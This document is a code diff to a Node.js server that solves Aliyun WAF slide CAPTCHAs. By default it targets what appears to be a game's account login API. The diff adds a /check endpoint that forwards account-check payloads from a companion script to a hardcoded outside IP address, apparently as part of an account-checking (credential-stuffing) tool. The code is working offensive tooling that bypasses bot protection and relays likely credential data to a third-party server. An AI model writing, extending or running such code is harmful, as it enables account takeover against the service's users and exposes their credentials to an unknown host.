@@ -244,6 +244,36 @@ class AliyunCaptchaSolver {
 //  HTTP server + Web GUI
 // ====
 
+// FIX: default Aliyun WAF challenge target URL.
+// Priority: ?url= query param > env WAF_TARGET_URL > this default.
+const DEFAULT_TARGET_URL = process.env.WAF_TARGET_URL || 'https://mtpassapi.moba5v5.com/mpass';
+
+// FIX: upstream checker backend where clienter.py's /check payloads go.
+// Override via env CHECKER_URL (or legacy API_URL).
+const CHECKER_URL = (process.env.CHECKER_URL || process.env.API_URL || 'http://13.140.67.205:10000').replace(/\/+$/, '');
+
+function readJsonBody(req, limit = 1024 * 1024) {
+  return new Promise((resolve, reject) => {
+    let body = '';
+    let size = 0;
+    req.on('data', (chunk) => {
+      size += chunk.length;
+      if (size > limit) {
+        reject(new Error('payload too large'));
+        try { req.destroy(); } catch (e) {}
+        return;
+      }
+      body += chunk;
+    });
+    req.on('end', () => {
+      if (!body) return resolve({});
+      try { resolve(JSON.parse(body)); }
+      catch (e) { reject(new Error('invalid JSON body')); }
+    });
+    req.on('error', reject);
+  });
+}
+
 const server = http.createServer(async (req, res) => {
   const parsed = new URL(req.url, 'http://localhost');
   const pathname = parsed.pathname;
@@ -256,8 +286,49 @@ const server = http.createServer(async (req, res) => {
 
   if (req.method === 'OPTIONS') { res.writeHead(200); res.end(); return; }
 
+  // ---- health endpoint consumed by clienter.py at startup ----
+  if (pathname === '/health' || pathname === '/healthz' || pathname === '/status') {
+    res.writeHead(200, { 'Content-Type': 'application/json', 'X-Powered-By': '@ZyronDevv' });
+    res.end(JSON.stringify({
+      author: '@ZyronDevv',
+      status: 'ok',
+      success: true,
+      service: 'aliyun-captcha-solver',
+      playwright: !!playwright,
+      checker: CHECKER_URL,
+      target: DEFAULT_TARGET_URL,
+      uptime: process.uptime(),
+      timestamp: Date.now()
+    }));
+    return;
+  }
+
+  // ---- /check proxy — forwards clienter.py account checks to the real backend ----
+  if (pathname === '/check' && req.method === 'POST') {
+    try {
+      const obj = await readJsonBody(req);
+      // If client didn't specify a waf target, inject the default.
+      if (!obj.waf_url && DEFAULT_TARGET_URL) obj.waf_url = DEFAULT_TARGET_URL;
+      const upstream = await fetch(`${CHECKER_URL}/check`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify(obj)
+      });
+      const txt = await upstream.text();
+      let out = txt;
+      try { out = JSON.parse(txt); } catch (e) { /* pass through raw */ }
+      res.writeHead(upstream.status, { 'Content-Type': 'application/json', 'X-Powered-By': '@ZyronDevv' });
+      res.end(typeof out === 'string' ? out : JSON.stringify(out));
+    } catch (e) {
+      res.writeHead(502, { 'Content-Type': 'application/json', 'X-Powered-By': '@ZyronDevv' });
+      res.end(JSON.stringify({ status: 'error', message: e.message }));
+    }
+    return;
+  }
+
   if (pathname === '/solve') {
-    const targetUrl = q.url || q.target;
+    // FIX: fall back to the default target URL when ?url= is omitted.
+    const targetUrl = q.url || q.target || DEFAULT_TARGET_URL;
     let proxyUrl = null;
     if (q.proxy) {
       const p = q.proxy.split(':');
@@ -275,11 +346,6 @@ const server = http.createServer(async (req, res) => {
       res.end(JSON.stringify({author:'@ZyronDevv',success:false,error:'URL must start with http:// or https://'}));
       return;
     }
-    if (!targetUrl) {
-      res.writeHead(400, {'Content-Type':'application/json'});
-      res.end(JSON.stringify({author:'@ZyronDevv',success:false,error:'Missing "url" parameter'}));
-      return;
-    }
 
     try {
       console.log(`[*] Request: ${targetUrl}`);
@@ -289,10 +355,10 @@ const server = http.createServer(async (req, res) => {
       const token = result.slice(i + 1);
       console.log(`    [+] Solved in ${elapsed}s`);
       res.writeHead(200, {'Content-Type':'application/json','X-Powered-By':'@ZyronDevv'});
-      res.end(JSON.stringify({author:'@ZyronDevv',success:true,token,elapsed:elapsed+'s'}));
+      res.end(JSON.stringify({author:'@ZyronDevv',success:true,target:targetUrl,token,elapsed:elapsed+'s'}));
     } catch (e) {
       res.writeHead(500, {'Content-Type':'application/json','X-Powered-By':'@ZyronDevv'});
-      res.end(JSON.stringify({author:'@ZyronDevv',success:false,error:e.message}));
+      res.end(JSON.stringify({author:'@ZyronDevv',success:false,target:targetUrl,error:e.message}));
     }
   } else if (pathname === '/') {
     res.writeHead(200, {'Content-Type':'text/html'});
@@ -305,20 +371,22 @@ const server = http.createServer(async (req, res) => {
   button:hover{background:#0056b3}
   .result{margin-top:20px;padding:10px;background:#f8f9fa;border-radius:4px;word-break:break-all}
   .error{color:#dc3545}.success{color:#28a745}.loading{color:#ffc107}
+  .hint{color:#6c757d;font-size:12px}
 </style></head><body><div class="container">
 <h1>Aliyun Captcha Solver</h1>
-<p>Enter a target URL containing an Aliyun slide challenge.</p>
-<input type="text" id="urlInput" placeholder="https://mtpassapi.moba5v5.com/mpass">
+<p>Target URL (pre-filled with default; override as needed):</p>
+<input type="text" id="urlInput" value="${DEFAULT_TARGET_URL.replace(/"/g, '&quot;')}" placeholder="https://mtpassapi.moba5v5.com/mpass">
+<p class="hint">Leave unchanged to use the server default: <code>${DEFAULT_TARGET_URL.replace(/</g, '&lt;')}</code></p>
 <button onclick="solveWAF()">Solve</button>
 <div id="result"></div></div>
 <script>
 async function solveWAF(){
   const u=document.getElementById('urlInput').value.trim();
   const r=document.getElementById('result');
-  if(!u){r.innerHTML='<p class="error">Enter a URL</p>';return}
   r.innerHTML='<p class="loading">Solving...</p>';
   try{
-    const resp=await fetch('/solve?url='+encodeURIComponent(u));
+    const qs = u ? ('?url='+encodeURIComponent(u)) : '';
+    const resp=await fetch('/solve'+qs);
     const d=await resp.json();
     if(resp.ok&&d.success){r.innerHTML='<h3 class="success">✓ Result:</h3><div class="result">'+d.token+'</div>'}
     else{r.innerHTML='<p class="error">Error: '+(d.error||'Unknown')+'</p>'}
@@ -337,8 +405,11 @@ server.listen(PORT, () => {
   console.log('\n====');
   console.log(` Aliyun Solver running on port ${PORT} - by @ZyronDevv`);
   console.log('====');
-  console.log(`Browser: http://localhost:${PORT}`);
-  console.log(`API:     http://localhost:${PORT}/solve?url=<URL>`);
+  console.log(`Browser:      http://localhost:${PORT}`);
+  console.log(`API:          http://localhost:${PORT}/solve?url=<URL>`);
+  console.log(`Default WAF:  ${DEFAULT_TARGET_URL}`);
+  console.log(`Health:       http://localhost:${PORT}/health`);
+  console.log(`Check proxy:  POST http://localhost:${PORT}/check -> ${CHECKER_URL}/check`);
   console.log(`Playwright JS: ${playwright ? 'YES' : 'NO (run: npm i playwright)'}`);
   console.log(`Browser binary: tries bundled Chromium → installed Chrome → installed Edge\n`);
 });
